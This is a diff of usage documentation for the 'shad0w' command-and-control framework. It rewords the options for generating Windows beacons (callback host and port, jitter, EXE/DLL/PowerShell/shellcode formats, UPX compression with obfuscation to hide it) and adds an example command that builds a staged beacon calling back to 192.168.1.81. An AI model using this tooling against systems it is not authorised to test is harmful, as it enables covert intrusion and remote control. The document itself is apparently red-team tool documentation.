@@ -88,36 +88,39 @@ Currently there is only support for 64-bit Windows. In the future, there will be
 
 ### Address
 
-The IP/domain that the beacon will connect back to. It can either be a redirector or the C2 depending on your tradecraft. This can be set with the -H flag.
+The IP address or domain that the beacon will connect back to. This can either be a redirector or the C2 depending on your tradecraft. This option can be set with the -H flag.
 
 ### Port
 
-The port that the beacon will call back on. By default, it is set to 443. This can be changed with the -P flag.
+The port that the beacon will call back on. By default, this is set to 443. This option can be changed with the -P flag.
 
 ### Jitter
 
-Jitter is the delay between callbacks that the beacon will make. By default, it is set to 1 second. This can be changed with the -j flag.
+The delay between callbacks that the beacon will make. By default, this is set to 1 second. This option can be changed with the -j flag.
 
 ### Format
 
-This is the format of the beacon. Currently there are 4 different formats: EXE, DLL, PowerShell and ShellCode. They correspond to exe, dll, psh and raw respectively. This can be set with the -f flag.
+The format of the beacon. Currently there are 4 different formats: EXE, DLL, PowerShell and ShellCode. They correspond to exe, dll, psh and raw respectively. This option can be set with the -f flag.
 
 ### Output
 
-This is the file to store the generated beacon in. This can be set with the -o flag.
+The file used to store the generated beacon. This option can be set with the -o flag.
 
 ### No Shrink
 
-Because of the JSON library the beacons use they can be quite big. The reduce the size when being generated the EXE will be compressed via UPX then some obfuscation methods are used to hide the fact UPX was used. To skip out this stage you can use the -n flag.
+Because of the JSON library that the beacons uses, the file size can be quite big. To reduce the file size, the EXE will be compressed via [UPX](https://upx.github.io). Obfuscation methods are then leveraged to hide the fact that UPX was used. To skip this stage, use the -n flag.
 
 ### Debug Mode
 
-To compile the beacon in debug mode use the -d flag.
+To compile the beacon in debug mode, use the -d flag.
+
+### Example
 
 Below is an example of generating a secure staged beacon in EXE format.
 
-$ shad0w beacon -p x64/windows/secure -H 192.168.1.81 -f exe -o beacon.exe
-shad0w_beacon_gen-2
+```
+shad0w beacon -p x64/windows/secure -H 192.168.1.81 -f exe -o beacon.exe
+```
 
 ## Setting Up the C2
 
